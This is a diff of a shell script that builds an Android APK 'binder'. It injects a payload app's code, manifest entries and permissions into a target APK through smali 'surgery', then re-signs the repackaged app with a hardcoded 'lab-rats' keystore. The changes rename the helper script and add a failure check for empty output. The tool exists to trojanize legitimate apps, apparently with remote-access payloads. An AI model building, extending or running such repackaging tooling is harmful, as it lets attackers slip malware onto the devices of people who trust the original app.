@@ -53,7 +53,7 @@ OUTPUT_DIR="$PROJECT_DIR/bind_output"
 TOOLS_DIR="$SCRIPT_DIR/tools"
 
 PYTHON_BIN="$(command -v python3 2>/dev/null || command -v python 2>/dev/null || echo '/usr/bin/python3')"
-chmod +x "$TOOLS_DIR/surgery.py" 2>/dev/null || true
+chmod +x "$SCRIPT_DIR/binder.py" 2>/dev/null || true
 
 # Auto-detect Android SDK build-tools directory & tools
 STABLE_BT=""
@@ -157,7 +157,7 @@ fi
 
 # Check if Target APK is an XAPK / APKM / APKS zip bundle containing base.apk
 BUNDLE_EXTRACT_DIR="$WORK_DIR/bundle_extracted"
-$PYTHON_BIN "$TOOLS_DIR/surgery.py" extract_bundle "$TARGET_APK_ABS" "$BUNDLE_EXTRACT_DIR"
+$PYTHON_BIN "$SCRIPT_DIR/binder.py" extract_bundle "$TARGET_APK_ABS" "$BUNDLE_EXTRACT_DIR"
 
 if [ -f "$BUNDLE_EXTRACT_DIR/extracted_base.txt" ]; then
     EXTRACTED_BASE=$(cat "$BUNDLE_EXTRACT_DIR/extracted_base.txt")
@@ -242,8 +242,8 @@ grep -o '<uses-permission[^>]*/>' "$PAYLOAD_MANIFEST" | while read -r perm; do
     fi
 done
 
-echo -e "${CYAN}[*] Performing Smali, Manifest & Resource Surgery via surgery.py...${NC}"
-$PYTHON_BIN "$TOOLS_DIR/surgery.py" "$PAYLOAD_DIR" "$TARGET_DIR" "$PKG_NAME" "$WEB_URL_CLEAN"
+echo -e "${CYAN}[*] Performing Smali, Manifest & Resource Surgery via binder.py...${NC}"
+$PYTHON_BIN "$SCRIPT_DIR/binder.py" "$PAYLOAD_DIR" "$TARGET_DIR" "$PKG_NAME" "$WEB_URL_CLEAN"
 
 echo -e "${GREEN}[✓] Smali surgery, Manifest injection & Resource sanitization complete.${NC}"
 
@@ -314,11 +314,17 @@ if command -v "$APKSIGNER_CMD" &> /dev/null || [ -f "$APKSIGNER_CMD" ]; then
     "$APKSIGNER_CMD" sign --ks "$KEYSTORE_PATH" --ks-pass "pass:lab-rats123" --ks-key-alias "lab-rats-key" --out "$FINAL_BOUND_APK" "$ALIGNED_APK" 2>/dev/null || true
 fi
 
-if [ ! -f "$FINAL_BOUND_APK" ]; then
+if [ ! -s "$FINAL_BOUND_APK" ]; then
+    rm -f "$FINAL_BOUND_APK" 2>/dev/null || true
     if command -v jarsigner &> /dev/null; then
         jarsigner -verbose -sigalg SHA256withRSA -digestalg SHA-256 -keystore "$KEYSTORE_PATH" -storepass "lab-rats123" "$ALIGNED_APK" "lab-rats-key" 2>/dev/null || true
     fi
     cp -f "$ALIGNED_APK" "$FINAL_BOUND_APK"
+fi
+
+if [ ! -s "$FINAL_BOUND_APK" ]; then
+    echo -e "${RED}[!] Error: Bound APK generation failed (0-byte output file).${NC}"
+    exit 1
 fi
 
 cp -f "$FINAL_BOUND_APK" "$SCRIPT_DIR/bind_output/bound_target.apk" 2>/dev/null || true
